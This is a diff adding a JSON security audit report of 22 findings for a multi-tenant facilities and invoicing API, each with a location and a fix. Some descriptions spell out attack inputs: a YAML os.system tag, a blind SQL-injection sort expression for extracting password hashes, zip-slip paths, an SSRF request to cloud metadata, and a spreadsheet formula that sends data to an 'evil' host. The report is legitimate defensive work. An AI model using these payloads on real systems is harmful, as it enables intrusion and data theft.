@@ -1,0 +1,202 @@
+{
+  "findings": [
+    {
+      "id": "F-001",
+      "title": "Any user can make themselves admin through PATCH /users/me",
+      "severity": "CRITICAL",
+      "confidence": "CONFIRMED",
+      "location": "fdesk/domains/users/routes.py:21-23; fdesk/domains/users/schemas.py:21-39",
+      "description": "update_me validates the body with UserAdminUpdate (role, is_active, approval_limit) instead of the unused UserSelfUpdate (name, phone). A viewer can send {\"role\": \"admin\", \"approval_limit\": \"9999999999\"} and gain full admin rights in their organization (users, integrations, settings), or a manager can raise their own approval limit and approve invoices of any size. update_user bumps token_version, so the caller just signs in again with the new role. The existing test only covers PATCH /users/{id}, not /me.",
+      "fix": "Use UserSelfUpdate for PATCH /users/me so only name and phone can change. Add a test that PATCH /users/me with role, is_active or approval_limit returns 422."
+    },
+    {
+      "id": "F-002",
+      "title": "Password reset tokens are predictable (SHA-1 of email and timestamp)",
+      "severity": "CRITICAL",
+      "confidence": "CONFIRMED",
+      "location": "fdesk/domains/auth/service.py:30-32; fdesk/domains/auth/service.py:40-48; fdesk/domains/auth/models.py:15",
+      "description": "_reset_token is sha1(f\"{email}:{int(time.time())}\"). An unauthenticated attacker who knows a user's email (for example an admin) asks for a reset, notes the server time from the response Date header, and computes the token for the few seconds around it, then calls /auth/reset/confirm to set a new password. This is account takeover of any user, including admins. The token is also stored in plaintext, so anyone who can read the database or a backup can use live reset links.",
+      "fix": "Generate the token with secrets.token_urlsafe(32), store only a SHA-256 hash of it, and look it up by hash in confirm_reset. Keep the short expiry and single use."
+    },
+    {
+      "id": "F-003",
+      "title": "Unsafe YAML loading of the import mapping file allows remote code execution",
+      "severity": "CRITICAL",
+      "confidence": "CONFIRMED",
+      "location": "fdesk/domains/imports/service.py:38-45; fdesk/domains/imports/routes.py:33-41",
+      "description": "parse_mapping calls yaml.load(..., Loader=yaml.Loader) on the uploaded mapping file. yaml.Loader builds arbitrary Python objects, so a tag such as !!python/object/apply:os.system [\"...\"] runs commands in the API process. Any manager of any tenant can upload this file, and the code then runs with the API's database credentials and SECRET_KEY, which affects every tenant.",
+      "fix": "Use yaml.safe_load (or accept JSON instead), and check that the result is a flat dict of str to str with a size limit."
+    },
+    {
+      "id": "F-004",
+      "title": "Attachment download skips the tenant check (cross-organization file read)",
+      "severity": "HIGH",
+      "confidence": "CONFIRMED",
+      "location": "fdesk/domains/attachments/routes.py:35-40",
+      "description": "download_attachment fetches the row with attachments.get(db, item_id), which the repository documents as having no tenant check and being for jobs only. Any signed-in user of any organization, including a viewer, can walk the sequential IDs through /attachments/{id}/download and download every other organization's files (work-order photos, inspection reports, PDFs). The metadata route right above it uses get_for_org correctly.",
+      "fix": "Use attachments.get_for_org(db, user.org_id, item_id) and return 404 when it returns None. Add a cross-org test with the existing other_org_headers fixture."
+    },
+    {
+      "id": "F-005",
+      "title": "Zip slip in inspection photo import allows writing files outside the storage folder",
+      "severity": "HIGH",
+      "confidence": "CONFIRMED",
+      "location": "fdesk/domains/inspections/photos.py:39-50",
+      "description": "Each archive entry is written to os.path.join(target, member.filename) without normalizing the path. An entry named ../../../<other_org_id>/inspections/<id>/x.jpg, or an absolute path such as /var/lib/fdesk/files/2/abc.png, writes outside the inspection folder. A technician can overwrite another tenant's stored files, or any .jpg/.png/.heic path the service user can write. The bypass skips core.storage.safe_join, which the rest of the code relies on. Duplicate names inside one archive, or across uploads, also overwrite earlier files while several attachment rows point to the same key, so deleting one attachment deletes the file the others point to. The stored files are not checked to be images either.",
+      "fix": "Do not use the names from the archive as paths. Store each photo with storage.save(user.org_id, basename, data), which generates a unique key under safe_join. Reject entries whose normalized name is absolute or contains '..'. Optionally check the image magic bytes."
+    },
+    {
+      "id": "F-006",
+      "title": "Server-side request forgery in import from URL, with the response echoed back",
+      "severity": "HIGH",
+      "confidence": "CONFIRMED",
+      "location": "fdesk/domains/imports/service.py:83-89; fdesk/domains/imports/service.py:66-68; fdesk/domains/imports/routes.py:44-46",
+      "description": "import_from_url calls requests.get(url) directly. There is no urls.validate_public_url or fetch_public check, redirects are followed, and any port is allowed. A manager can make the server fetch cloud metadata (http://169.254.169.254/...), Redis or PostgreSQL admin endpoints, or internal services. The response is parsed as CSV, and rows that fail validation are stored verbatim in job.errors ('values': row), which any user in the org can read through GET /imports/{id}, so internal responses can be read back. The whole body is also downloaded before the size check (no streaming limit), which allows memory exhaustion.",
+      "fix": "Download through core.urls.fetch_public, with streaming and a byte cap (stream=True, read at most max_upload_bytes+1). Do not echo raw row contents for failed rows, or limit them to the mapped field names."
+    },
+    {
+      "id": "F-007",
+      "title": "SQL injection through a saved report's sort field, run by the digest job",
+      "severity": "HIGH",
+      "confidence": "CONFIRMED",
+      "location": "fdesk/domains/reports/service.py:23-39; fdesk/domains/reports/repository.py:28-36; fdesk/jobs/digest.py:30-37",
+      "description": "run_report puts the sort string into raw SQL (ORDER BY {sort}). The preview and CSV routes check it with check_sort, but create_report and update_report save any string up to 100 characters, and the hourly digest job passes report.sort straight to run_report. A manager can save a report with a sort such as (SELECT CASE WHEN (SELECT substr(password_hash,1,1) FROM users WHERE id=1)='s' THEN id ELSE -id END), schedule it, and read other tenants' data or password hashes one bit at a time from the row order of the emailed CSV.",
+      "fix": "Validate sort with check_sort (and columns against an allow-list) in create_report and update_report. In run_report, build ORDER BY from a whitelist and SQLAlchemy column objects instead of f-strings, so the job is safe even when stored values are bad."
+    },
+    {
+      "id": "F-008",
+      "title": "Invoices can be edited after submission or approval, which bypasses the approval limit",
+      "severity": "HIGH",
+      "confidence": "CONFIRMED",
+      "location": "fdesk/domains/invoices/service.py:39-52; fdesk/domains/invoices/routes.py:38-41; fdesk/jobs/invoice_run.py:25-37",
+      "description": "update_invoice only blocks status 'paid'. Any technician can change amount, vendor_id or number on an invoice that is 'submitted' or already 'approved', and the weekly payment run then pays the changed amount to the changed vendor. That defeats the approval limit and the rule that you cannot approve your own invoice: get a small invoice approved, then raise it to any amount. A manager can also edit someone else's submitted invoice and then approve it as a non-submitter.",
+      "fix": "Allow edits only while the status is 'draft' or 'rejected', and only by the submitter or a manager. If editing a submitted invoice must be allowed, reset it to 'draft' and clear approved_by and approved_at. Audit the old and new amounts."
+    },
+    {
+      "id": "F-009",
+      "title": "Outbound URL checks are open to DNS rebinding, and redirects receive the signature headers",
+      "severity": "MEDIUM",
+      "confidence": "LIKELY",
+      "location": "fdesk/core/urls.py:18-46; fdesk/domains/integrations/service.py:67-75",
+      "description": "validate_public_url resolves the hostname and checks the addresses, but requests.request then resolves it again. A hostname with a short TTL that alternates between a public IP and 127.0.0.1 or 169.254.169.254 passes the check and the request still reaches internal addresses (webhook test and delivery). On redirects the custom headers (X-Fdesk-Signature and timestamp) are sent on to the new host.",
+      "fix": "Connect to the IP address that was validated: resolve once and use a transport adapter that pins it while keeping SNI and the Host header, or send requests through an egress proxy that enforces the allow-list. Remove the signature headers when the redirect goes to another host, or don't follow redirects for webhooks."
+    },
+    {
+      "id": "F-010",
+      "title": "Webhook delivery replays all past events after a worker restart and drops failed deliveries",
+      "severity": "MEDIUM",
+      "confidence": "CONFIRMED",
+      "location": "fdesk/jobs/webhooks.py:16-34",
+      "description": "The cursor _last_seen is a module global that starts at 0. Every worker restart or deploy resends every historical work_order and invoice event (500 per minute) to every active integration, and an integration created today receives years of old events. Failed deliveries are only logged and never retried, because the cursor has already moved past them. Deliveries also run one after another with 10-second timeouts inside one DB session.",
+      "fix": "Store delivery state in the database (an outbox table or a per-integration last_event_id), start new integrations at the current maximum ID, and retry failed deliveries with backoff. Include an event ID so receivers can drop duplicates."
+    },
+    {
+      "id": "F-011",
+      "title": "The payment run is not atomic with its emails and also runs on every worker start",
+      "severity": "MEDIUM",
+      "confidence": "LIKELY",
+      "location": "fdesk/jobs/invoice_run.py:24-43; fdesk/worker.py:16-25",
+      "description": "The job emails each org's bank file inside the loop and commits once at the end. If mail fails for a later org, or the commit fails, the transaction rolls back, but the earlier orgs have already received bank files. Their invoices stay 'approved' and appear again in the next run, so they can be paid twice. The schedule is in memory (next_run starts at 0), so this 'weekly' run runs at every worker restart, and two workers would run it at the same time. SELECT ... FOR UPDATE on every approved invoice in all tenants is held while talking to SMTP.",
+      "fix": "Process one org per transaction: mark its invoices paid with a payment-run ID and commit, then send the email (or queue it through an outbox). Keep the last run time in the database and use an advisory lock so only one worker runs the job."
+    },
+    {
+      "id": "F-012",
+      "title": "Formula injection in the payment-run bank file",
+      "severity": "MEDIUM",
+      "confidence": "LIKELY",
+      "location": "fdesk/jobs/invoice_run.py:32-35",
+      "description": "invoice.number (set by technicians), vendor.name and tax_id (set by managers) are written to payment-run.csv without the formula escaping that reports.to_csv applies. A value such as =HYPERLINK(\"http://evil/?\"&A1) or a DDE payload runs when an admin opens the bank file in a spreadsheet, and this file drives real payments.",
+      "fix": "Run every cell through the same escaping as reports.to_csv (fixed as in F-013), or validate invoice numbers and vendor names against a strict character set."
+    },
+    {
+      "id": "F-013",
+      "title": "The CSV formula escaping in report exports is incomplete",
+      "severity": "LOW",
+      "confidence": "LIKELY",
+      "location": "fdesk/domains/reports/service.py:42-52",
+      "description": "to_csv adds a quote only before cells starting with = + - @. Cells starting with a tab, a carriage return, or spaces before = are not escaped, and some spreadsheet programs still evaluate them. The quote is also added to plain negative numbers, which changes the exported values.",
+      "fix": "Also escape cells starting with \\t, \\r or \\n (after stripping leading whitespace). Leave values that parse as numbers unescaped."
+    },
+    {
+      "id": "F-014",
+      "title": "Password reset leaks which emails exist and can be used to flood an inbox",
+      "severity": "LOW",
+      "confidence": "LIKELY",
+      "location": "fdesk/domains/auth/service.py:35-48; fdesk/domains/auth/routes.py:26-31",
+      "description": "For a registered email the request writes to the database and sends mail over SMTP synchronously, and an SMTP error becomes a 500. For an unknown email it returns at once. Response time and errors therefore reveal which emails are accounts. The only throttle is per client IP (5 per minute), so a victim's inbox can be flooded from many IPs.",
+      "fix": "Send the reset email from a background job or queue so both paths do the same work, catch mail errors, and add a per-email rate limit."
+    },
+    {
+      "id": "F-015",
+      "title": "The webhook signing secret is never shown to the customer",
+      "severity": "LOW",
+      "confidence": "CONFIRMED",
+      "location": "fdesk/domains/integrations/service.py:37; fdesk/domains/integrations/schemas.py:27-37",
+      "description": "create_integration generates a secret and signs every delivery with it, but IntegrationOut leaves it out and no endpoint returns or rotates it. Receivers cannot verify X-Fdesk-Signature, so in practice they accept unsigned or forged webhooks.",
+      "fix": "Return the secret once in the create response, or through a separate admin-only reveal or rotate endpoint, and document how to verify the signature."
+    },
+    {
+      "id": "F-016",
+      "title": "An explicit null in a PATCH body causes 500 errors",
+      "severity": "LOW",
+      "confidence": "LIKELY",
+      "location": "fdesk/core/crud.py:47-51; fdesk/domains/invoices/service.py:48-49; fdesk/domains/amenities/service.py:28-31",
+      "description": "The update schemas declare optional fields as X | None with default None, and the services use model_dump(exclude_unset=True), so {\"name\": null} or {\"amount\": null} is passed through to apply_updates. NOT NULL columns then raise IntegrityError at flush or commit, and quantize(None) raises TypeError, so the API returns 500 instead of 422. The same pattern is in every domain built from the template.",
+      "fix": "Use exclude_none=True for fields that cannot be null, or add validators that reject explicit nulls for NOT NULL columns."
+    },
+    {
+      "id": "F-017",
+      "title": "One row with an invalid reference aborts the whole CSV import",
+      "severity": "LOW",
+      "confidence": "CONFIRMED",
+      "location": "fdesk/domains/imports/service.py:62-70",
+      "description": "run_import catches only ValidationError and BadRequest. The create services raise NotFound (an HTTPException, not a BadRequest) for an unknown building_id or unit_id, and database errors raise IntegrityError. Either one propagates, rolls back the whole request, and loses the ImportJob record. The status is also 'failed' when most rows were imported.",
+      "fix": "Also catch HTTPException and SQLAlchemyError for each row (inside the savepoint) and record them as row errors. Use a 'partial' status when some rows succeed."
+    },
+    {
+      "id": "F-018",
+      "title": "No ownership check when editing authored records",
+      "severity": "LOW",
+      "confidence": "CONFIRMED",
+      "location": "fdesk/domains/comments/routes.py:37-39; fdesk/domains/comments/service.py:25-34; fdesk/domains/survey_responses/routes.py:37-39",
+      "description": "Any technician can rewrite any other user's work-order comment, and any viewer can edit any survey response in the organization. Authorship (author_id) is kept, so the change looks like the original author wrote it.",
+      "fix": "Allow updates only by the author, or by a manager or higher, and make comments append-only or keep their edit history."
+    },
+    {
+      "id": "F-019",
+      "title": "SLA deadlines are computed in UTC and ignore the organization's timezone and SLA settings",
+      "severity": "LOW",
+      "confidence": "LIKELY",
+      "location": "fdesk/jobs/sla.py:22; fdesk/core/timeutil.py:5-29; fdesk/domains/org_settings/schemas.py:12",
+      "description": "add_business_hours applies 08:00-18:00 Monday-Friday to created_at in UTC. For a US organization, business hours are shifted by 5-8 hours, so overdue notices fire too early or too late. The timezone and sla_policy org settings exist but are never read. Org settings also allow duplicate keys, because nothing enforces one value per key.",
+      "fix": "Convert to the organization's timezone setting before applying business hours, use sla_policy if present, and add a unique constraint on (org_id, key) for org settings."
+    },
+    {
+      "id": "F-020",
+      "title": "Login throttling allows targeted lockout and is per proxy IP when deployed",
+      "severity": "LOW",
+      "confidence": "POSSIBLE",
+      "location": "fdesk/domains/auth/routes.py:17-19; Dockerfile:12; fdesk/core/ratelimit.py:14-16",
+      "description": "The per-email bucket lets anyone lock a known user (for example the admin) out by sending 10 bad passwords a minute. Uvicorn's --proxy-headers trusts X-Forwarded-For only from 127.0.0.1 by default. In the container the proxy is elsewhere, so request.client.host is the proxy's IP and the per-IP bucket is shared by all users. INCR and EXPIRE are separate calls, so a crash between them leaves a key that never expires.",
+      "fix": "Set FORWARDED_ALLOW_IPS to the proxy address, use progressive delays or a CAPTCHA instead of a hard per-account block, and set the expiry atomically (SET NX EX, or a pipeline)."
+    },
+    {
+      "id": "F-021",
+      "title": "Inviting a user reveals emails registered in other organizations",
+      "severity": "LOW",
+      "confidence": "CONFIRMED",
+      "location": "fdesk/domains/users/service.py:16-18; fdesk/domains/users/models.py:15",
+      "description": "Emails are unique across all tenants, and invite_user returns 409 'A user with that email already exists' even when the account belongs to another organization. Any admin can use this to check whether a given person uses the product with another customer.",
+      "fix": "Return a generic response, or scope uniqueness to (org_id, email) if the login flow can tell tenants apart."
+    },
+    {
+      "id": "F-022",
+      "title": "Scheduled report recipients are not validated",
+      "severity": "INFO",
+      "confidence": "CONFIRMED",
+      "location": "fdesk/domains/reports/schemas.py:17; fdesk/domains/reports/schemas.py:29; fdesk/jobs/digest.py:36-37",
+      "description": "recipients is list[str] with no email validation and no domain restriction. Any manager can schedule full table exports (SELECT * of tenants, invoices and so on) to external addresses, and a bad address makes the digest fail every hour.",
+      "fix": "Use list[EmailStr], optionally limit recipients to users in the organization or approved domains, and audit changes to recipients."
+    }
+  ]
+}
